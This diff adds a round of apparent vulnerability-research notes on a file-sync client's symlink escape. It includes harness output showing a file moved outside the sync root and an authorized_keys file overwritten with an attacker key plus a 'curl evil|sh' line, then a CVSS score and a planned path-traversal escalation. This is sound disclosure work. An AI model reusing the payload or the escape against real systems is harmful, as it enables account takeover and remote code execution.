@@ -17801,3 +17801,42 @@ folder is one integration test from either a finding or a closed note.
 
 **`4898779b` is titled *do not upload or create placeholders through symlinks* and touched four files. It did not
 touch this one — and this one renames through the same kind of path.**
+
+## Round 190: the symlink escape measured end to end — and it is 6.8, not 9
+
+**Two harnesses, each with its control:**
+
+```text
+rename through a symlinked parent
+  before: syncroot/file.txt=1  outside/file.txt=0
+  rc=0
+  after:  syncroot/file.txt=0  outside/file.txt=1
+
+overwrite with attacker content
+  before: authorized_keys [victims-real-key]
+  rc=0
+  after:  authorized_keys [ATTACKER-KEY / curl evil|sh]
+```
+
+**`PropagateRemoteMkdir::slotMkdir` is the one propagator job that writes without `localPathContainsSymlink`; the
+other ten call sites cover download, upload and shared jobs.**
+
+## The precondition that sets the score
+
+**A symlinked *directory* must already exist inside the sync root.** The server supplies everything else — the rename
+target and the content. **But it cannot create the symlink remotely.**
+
+```text
+AV:N/AC:H/PR:L/UI:N/S:U/C:N/I:H/A:H  =  6.8  Medium
+```
+
+**Moderate is $0 here. Calling it High would mean deleting the symlink precondition from the description, which is
+the one thing this project does not do.**
+
+## And the path to High, which is one round away
+
+**`_renameTarget` is assigned from the server's path data (`discovery.cpp:1141, 1817, 2075`) and no traversal
+validation of it was found.** If a `..` survives into `fullLocalPath`, **no symlink is needed** — AC becomes L and
+the score crosses 8.
+
+**That is the next round: one grep and one harness.**
